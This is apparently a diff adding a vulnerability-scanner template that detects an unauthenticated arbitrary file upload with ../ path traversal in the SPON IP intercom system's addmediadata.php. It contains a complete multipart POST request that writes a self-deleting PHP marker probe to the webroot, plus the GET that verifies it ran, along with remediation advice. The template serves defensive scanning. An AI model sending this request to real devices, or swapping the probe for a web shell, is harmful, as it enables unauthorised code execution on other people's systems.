@@ -1,0 +1,96 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-spon-addmediadata-upload-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /php/addmediadata.php
+      Headers: 'Content-Type: multipart/form-data; boundary=de3b7a45ced9f35720e192ff54eb83908644f0ec70b3dc6fb19b6b5f0828'
+      PostData: "--de3b7a45ced9f35720e192ff54eb83908644f0ec70b3dc6fb19b6b5f0828\r\nContent-Disposition: form-data; name=\"fullpath\"\r\n\r\n../\r\n--de3b7a45ced9f35720e192ff54eb83908644f0ec70b3dc6fb19b6b5f0828\r\nContent-Disposition: form-data; name=\"subpath\"\r\n\r\n/\r\n--de3b7a45ced9f35720e192ff54eb83908644f0ec70b3dc6fb19b6b5f0828\r\nContent-Disposition: form-data; name=\"file\"; filename=\"ts7f3a9c2e8b1d4p6.php\"\r\nContent-Type: application/octet-stream\r\n\r\n<?php echo \"ts7f3a9c2e8b1d4p6\";unlink(__FILE__);?>\r\n--de3b7a45ced9f35720e192ff54eb83908644f0ec70b3dc6fb19b6b5f0828--\r\n"
+      AdditionalParams: ""
+      Remark: fullpath 穿越上传只回显标记并自删除的 PHP 探针
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.php
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探针文件，验证标记回显（文件已被自删除逻辑清理）
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: SPON
+Lang:
+    - php
+Tags:
+    - upload
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 世邦通信 SPON IP 网络对讲广播系统 addmediadata.php 任意文件上传（取回验证）
+        Description: |
+            世邦通信 SPON IP 网络对讲广播系统 /php/addmediadata.php 接口未鉴权，fullpath 参数
+            可 ../ 穿越控制上传落盘目录，任意 PHP 文件落盘即被解析（XVE-2024-19281 同源问题）。
+            判定依据（两步取回验证）：第 1 步上传只 echo 探测标记 ts7f3a9c2e8b1d4p6 并自删除的 PHP
+            探针，第 2 步 GET /ts7f3a9c2e8b1d4p6.php；只有 PHP 真的被解析执行、响应包含标记才命中，
+            误报率极低。
+            已知边界：覆盖 fullpath=../ 落盘到 /php 上级（Web 根）的部署；探针执行一次即自删除。
+        Solution: |
+            对 addmediadata.php 做鉴权，fullpath/subpath 做路径白名单；上传目录禁用脚本解析。
+        AffectedProducts: ""
+    en:
+        Name: SPON IP Intercom System addmediadata.php Arbitrary File Upload (Fetch-back Verify)
+        Description: |
+            The unauthenticated /php/addmediadata.php endpoint of the SPON IP network intercom system
+            allows ../ traversal in the fullpath parameter to control the upload directory; any dropped PHP
+            file is parsed (same root cause as XVE-2024-19281).
+            Detection (two-step fetch-back): step 1 uploads a PHP probe that only echoes the marker
+            ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /ts7f3a9c2e8b1d4p6.php; a hit requires the
+            PHP to actually execute and echo the marker.
+            Known limits: covers deployments where fullpath=../ lands in the webroot; the probe
+            self-deletes after one run.
+        Solution: |
+            Add auth to addmediadata.php, whitelist fullpath/subpath, and disable script parsing in upload
+            directories.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
